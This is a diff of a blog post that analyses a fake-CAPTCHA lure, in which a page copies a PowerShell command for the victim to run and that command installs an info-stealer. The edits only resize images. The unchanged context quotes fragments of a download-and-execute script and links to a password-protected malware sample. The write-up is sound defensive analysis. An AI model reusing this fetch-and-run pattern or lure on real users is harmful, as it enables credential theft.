@@ -14,19 +14,19 @@ However, this email was unusual. It prompted me to visit an external site, githu
 
 Fortunately, GitHub quickly identified the issue as fraudulent and removed it from my repository.
 
-![alt text](image-1.png)
+![alt text|80%](image-1.png)
 
 However, I still had the content of the malicious issue in my email. Out of curiosity, I clicked on the link provided.
 
 The website asked me to verify that I wasn't a robot. While this process is common when accessing certain websites via VPN, the human verification on this site seemed off—completely custom-built and not at all like the standard verifications by services such as Cloudflare.
 
-![alt text](image-2.png)
+![alt text|80%](image-2.png)
 
 After clicking the verification button, a text snippet (a PowerShell command) was automatically copied to my clipboard. The website then instructed me to paste and run the command using the `Run` dialog.
 
 This is highly suspicious since legitimate human verification methods typically involve solving a CAPTCHA or recognizing images or audio.
 
-![alt text](image-3.png)
+![alt text|80%](image-3.png)
 
 Here’s the PowerShell command that was copied to my clipboard:
 
@@ -45,7 +45,7 @@ Breaking Down the Command
 
 This is what the command looks like when pasted into the Run dialog:
 
-![alt text](image-25.png)
+![alt text|60%](image-25.png)
 
 Analyzing the Downloaded Script
 
@@ -67,7 +67,7 @@ Let's break it down:
 - `$webClient.DownloadFile($url1, $filePath1)` downloads the file and stores it in the specified location.
 - `Start-Process -FilePath $env:TEMP\SysSetup.exe` runs the downloaded file.
 
-![alt text](image-4.png)
+![alt text|80%](image-4.png)
 
 
 The infected file can be downloaded from [here](./l6E.exe.bin-infected.zip). The password for this file is: `infected`. 
@@ -80,7 +80,7 @@ Running a static analysis through VirusTotal shows that only 12 antivirus engine
 
 Interestingly, there’s already a comment on VirusTotal from someone who encountered the scam through a similar method.
 
-![alt text](image-15.png)
+![alt text|70%](image-15.png)
 
 
 ### Dynamic Analysis with Any.Run
@@ -105,7 +105,7 @@ I submitted the sample for further analysis using Triage. You can view the full 
 
 The stealer performs several discovery techniques, including browser information discovery, and tries to contact multiple domains.
 
-![alt text](image-9.png)
+![alt text|40%](image-9.png)
 
 
 ### Investigating the IP Address
@@ -116,9 +116,9 @@ I looked up the IP address hosting the web server, which provided information ab
 
 ![alt text](image-10.png)
 
-![alt text](image-11.png)
+![alt text|70%](image-11.png)
 
-![alt text](image-12.png)
+![alt text|75%](image-12.png)
 
 
 ### WHOIS Lookup of the Domain
